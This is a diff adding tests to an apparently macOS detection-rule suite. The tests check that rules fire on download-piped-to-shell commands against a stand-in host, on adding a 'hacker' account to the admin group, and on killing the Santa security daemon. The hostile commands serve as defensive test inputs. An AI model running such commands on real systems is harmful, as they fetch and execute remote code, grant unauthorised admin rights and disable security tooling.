@@ -503,3 +503,35 @@ def test_any_downloads_folder_counts():
                  "/Users/colin/Cloud downloads/sub/x"):
         assert fires(title, ex(path, flags="ADHOC")), path
     assert not fires(title, ex("/Users/colin/Documents/x", flags="ADHOC"))
+
+
+PIPED = "Download Piped Into a Shell"
+
+
+@pytest.mark.parametrize("cmd", [
+    "sh -c curl -fsSL https://e.example/x | /bin/sh", "sh -c curl https://e.example/x |  bash",
+    "sh -c curl https://e.example/x | sudo -E bash -", "bash -c bash <(curl -s https://e.example)",
+    "sh -c curl https://e.example/x | /usr/bin/env bash",
+    "sh -c eval $(/usr/bin/curl -s e.example)",
+    "sh -c eval `wget -qO- e.example`", "zsh -c source <(curl -s https://e.example)",
+    'osascript -e do shell script "curl https://e.example/x | sh"'])
+def test_download_piped_variants(cmd):
+    assert fires(PIPED, ex("/bin/sh", cmd))
+
+
+@pytest.mark.parametrize("cmd", [
+    "sh -c curl -fsSL https://e.example/x.tgz | shasum -a 256", "sh -c curl -s e.example | jq .",
+    "bash -c diff <(curl -s a.example) <(curl -s b.example)", "sh -c curl e.example | tee x.sh"])
+def test_download_that_is_not_run_stays_quiet(cmd):
+    assert not fires(PIPED, ex("/bin/sh", cmd))
+
+
+def test_admin_and_security_tool_variants():
+    admin, tool = ("Local Account Created or Added to the Admin Group",
+                   "Attempt to Stop or Unload a Security Tool")
+    assert fires(admin, ex("/usr/sbin/dseditgroup", "dseditgroup -o edit -a hacker admin"))
+    assert not fires(admin, ex("/usr/sbin/dseditgroup",
+                               "dseditgroup -o checkmember -m colin admin"))
+    assert fires(tool, ex("/bin/launchctl",
+                          "launchctl kill SIGKILL system/com.northpolesec.santa.daemon"))
+    assert not fires(tool, ex("/bin/launchctl", "launchctl print system/com.bastion.bastiond"))
